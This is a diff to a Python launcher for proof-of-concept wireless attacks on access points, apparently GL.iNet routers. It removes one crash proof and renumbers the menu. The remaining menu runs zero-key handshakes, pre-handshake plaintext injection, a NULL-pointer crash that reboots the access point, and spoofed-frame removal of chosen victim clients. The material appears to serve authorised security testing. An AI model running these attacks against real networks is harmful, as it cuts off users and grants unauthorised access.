@@ -4,8 +4,8 @@
     sudo python3 run.py                  (or without sudo if inject and tcpdump carry CAP_NET_RAW)
     python3 run.py --offline             (passive state search on a recorded capture; no interface)
 
-It only drives the numbered scripts in this directory; each of them can also be run directly (see --help of each).
-Use it only against equipment you own or are authorised to test. Two of the proofs reboot the access point.
+It drives the proof scripts in this directory; each can also be run directly (see --help).
+Use it only against equipment you own or are authorised to test. One of the proofs reboots the access point.
 """
 import argparse, os, shutil, struct, subprocess, sys, tempfile, threading, time
 HERE = os.path.dirname(os.path.abspath(__file__)); sys.path.insert(0, HERE)
@@ -199,7 +199,6 @@ def main():
         ('zero-key handshake through the WPS-element association (no router access)', psk or sae, 'needs a WPA2-PSK or SAE network'),
         ('zero-key handshake from the address of a WPA3 client that has left', sae, 'needs an SAE network and one real client'),
         ('unencrypted data accepted before the handshake completes', psk, 'needs a network with WPA2-PSK enabled'),
-        ('crash: OWE NULL pointer (REBOOTS THE ACCESS POINT)', psk or sae, ''),
         ('crash: message-4 NULL pointer (REBOOTS THE ACCESS POINT)', psk, 'needs a network with WPA2-PSK enabled'),
         ('remove a connected client with one spoofed Authentication frame', True, ''),
         ('remove a connected client with one 4-address frame (stopped by GL.iNet 4.11.x)', True, ''),
@@ -264,26 +263,25 @@ def main():
             print('\nThe proof marks success with an ARP entry on the access point, so it needs two addresses separated by a space: an IP in the access point\'s LAN range that no device uses, then the access point\'s own LAN IP (what a connected device shows as gateway/router; GL.iNet default 192.168.8.1, so for example "192.168.8.214 192.168.8.1").')
             ips = ask('"<unused LAN IP> <AP LAN IP>"', '192.168.8.214 192.168.8.1').split()
             if len(ips) == 2: run('04_preauth_plaintext_data.py', wssid + ips, common)
-        elif k in (4, 5):
+        elif k == 4:
             if ask('This REBOOTS the access point and disconnects everyone on it. Type REBOOT to continue') != 'REBOOT': continue
-            if k == 4: run('05_owe_null_deref_crash.py', wssid + ['--form', 'wpa2' if psk else 'wpa3', '--confirm-crash'], common)
-            else: run('06_msg4_null_deref_crash.py', wssid + ['--confirm-crash'], common)
-        elif k == 9:
+            run('06_msg4_null_deref_crash.py', wssid + ['--confirm-crash'], common)
+        elif k == 8:
             cap = capture_sae_login(a.tcpdump, a.iface, sn, bssid, ssid)
             if cap: run('sae_state_search.py', ['--pcap', cap, '--bssid', d.macs(bssid)], [])
         else:
             print('\nConnect the device %s and let it send some traffic. Looking for active clients (10 s) ...' % (
-                'whose address is to be used (a WPA3 client; it stays connected)' if k == 8 else 'that is to be removed')); time.sleep(10)
+                'whose address is to be used (a WPA3 client; it stays connected)' if k == 7 else 'that is to be removed')); time.sleep(10)
             cl = sn.clients_of(bssid)
             if cl:
                 i = choose('Active clients of this network:', ['%s  last heard %.0f s ago' % (d.macs(s), age) for s, age in cl], allow_none=True)
                 v = d.macs(cl[i][0]) if i is not None else ask('victim address (Enter to cancel)')
             else: v = ask('No client traffic heard. Enter the victim address (Enter to cancel)')
             if not v: continue
-            if k == 6:
+            if k == 5:
                 alg = ask('Algorithm: 1 = sent to the victim\'s own network (works against PMF clients); 0 = only when the selected network is ANOTHER network of the same AP', '1')
                 run('07_auth_frame_client_removal.py', ['--victim', v, '--alg', alg], common)
-            elif k == 7: run('08_four_address_client_removal.py', wssid + ['--victim', v], common)
+            elif k == 6: run('08_four_address_client_removal.py', wssid + ['--victim', v], common)
             else: run('09_pmf_category_bit.py', wssid + ['--victim', v], common)
     sn.close()
 
